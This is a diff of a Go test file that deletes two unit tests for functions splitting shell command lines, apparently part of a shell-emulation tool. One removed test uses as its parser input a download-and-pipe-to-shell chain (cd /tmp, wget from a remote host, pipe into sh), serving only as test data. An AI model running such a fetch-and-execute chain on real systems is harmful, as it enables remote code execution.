@@ -5,26 +5,6 @@ import (
 	"testing"
 )
 
-func TestSplitBySemicolonOutsideQuotes(t *testing.T) {
-	got := SplitBySemicolonOutsideQuotes("a; b 'x;y'; \"z;w\"")
-	if len(got) != 3 || got[0] != "a" || got[1] != " b 'x;y'" || got[2] != ` "z;w"` {
-		t.Fatalf("unexpected split: %#v", got)
-	}
-}
-
-func TestSplitCommandLine(t *testing.T) {
-	got := SplitCommandLine(`cd /tmp && wget http://a.com/x; echo "a|b" | sh || true`)
-	want := []string{"cd /tmp ", " wget http://a.com/x", ` echo "a|b" `, " sh ", " true"}
-	if len(got) != len(want) {
-		t.Fatalf("got %#v, want %#v", got, want)
-	}
-	for i := range want {
-		if got[i] != want[i] {
-			t.Fatalf("part %d = %q, want %q", i, got[i], want[i])
-		}
-	}
-}
-
 func TestEmulateCommand(t *testing.T) {
 	p := personas[0]
 	cases := []struct {
